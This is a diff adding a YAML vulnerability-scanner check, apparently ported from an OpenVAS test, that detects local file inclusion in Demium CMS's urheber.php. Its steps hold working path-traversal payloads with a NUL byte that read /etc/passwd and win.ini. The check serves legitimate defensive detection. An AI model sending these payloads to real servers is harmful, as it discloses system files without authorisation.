@@ -1,0 +1,146 @@
+# Demium CMS — local file inclusion in urheber.php (name parameter)
+#
+# urheber.php includes the file named by the name parameter without filtering; a ../ path ending in a NUL byte
+# (%00) reads any local file the web server can read.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests). For each of the web root, /demium and /cms:
+#   1. Gate: the directory's / or /index.php answers 200 and mentions "demium" or "CMS"; otherwise the directory
+#      is skipped.
+#   2. Control: urheber.php?name=../../../../../../../../../../etc/<random>%00 (a file that does not exist) must not
+#      return a passwd line or a win.ini section; an unanswered control skips the directory.
+#   3. GET urheber.php?name=../../../../../../../../../../etc/passwd%00 (and windows/win.ini) sent verbatim over a
+#      raw socket (an HTTP client would normalise the ../): a reply with root:x:0:0 (or [fonts]) is the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_demium_cms_multiple_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control, so a server echoing a canned file for every name is discarded.
+uid: 8c0d4f52-3b1e-4a97-b6d3-5e7a91c2f048
+name: "Demium CMS urheber.php name parameter local file inclusion"
+description: |
+  Detects the local file inclusion in the urheber.php script of Demium CMS.
+
+  For the web root and the /demium and /cms directories, the test first checks that the page belongs to Demium CMS,
+  then requests urheber.php with a ../ path to a file that does not exist as a control, then with a path to
+  /etc/passwd and windows/win.ini ending in a NUL byte. The finding is reported when only the real file paths
+  return the content of the file (a root entry, or the [fonts] section). The test only reads files.
+cves: []
+severity: medium
+cvss: 6.8
+category: file-read
+confidence_base: 0.30
+tags: [demium, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/demium", "/cms"]
+
+  - id: init-gate2
+    action: set_var
+    var_name: gate2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ini
+    action: set_var
+    var_name: ini
+    var_value: {connected: false, banner: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false, ready: false}
+
+  - id: gate-root
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: gate-index
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate2
+
+  - id: gate-check
+    action: script
+    store_as: res
+    code: |
+      let ok = |r| { r.status == 200 && type_of(r.body) == "string" && ereg("(demium|CMS)", r.body) };
+      #{ ok: false, ready: ok.call(gate) || ok.call(gate2) }
+
+  - id: rand
+    action: script
+    store_as: rnd
+    condition: "res.ready"
+    code: |
+      "noctis" + rand_hex(8)
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready"
+    send: "GET {{dir}}/urheber.php?name=../../../../../../../../../../etc/{{rnd}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    send: "GET {{dir}}/urheber.php?name=../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: read-ini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    send: "GET {{dir}}/urheber.php?name=../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ini
+
+  - id: check
+    action: script
+    store_as: res
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    code: |
+      let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
+      let hit = |r| { ereg("root:.*:0:0", body.call(r)) || stridx(body.call(r), "[fonts]") >= 0 };
+      #{ ok: (hit.call(pw) || hit.call(ini)) && !hit.call(ctl), ready: true }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Demium CMS urheber.php name parameter local file inclusion"
+        description: "{{dir}}/urheber.php returned the content of a local file for a ../ path in its name parameter (root entry of /etc/passwd or the [fonts] section of win.ini), and nothing for a file that does not exist: any file readable by the web server can be disclosed."
+        remediation: "Update Demium CMS or remove urheber.php; the name parameter must be validated against a fixed list of pages."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/urheber.php?name=../../../../../../../../../../etc/passwd%00 on port {{port}} returned the content of a local file; a nonexistent file did not"
+      stop: true
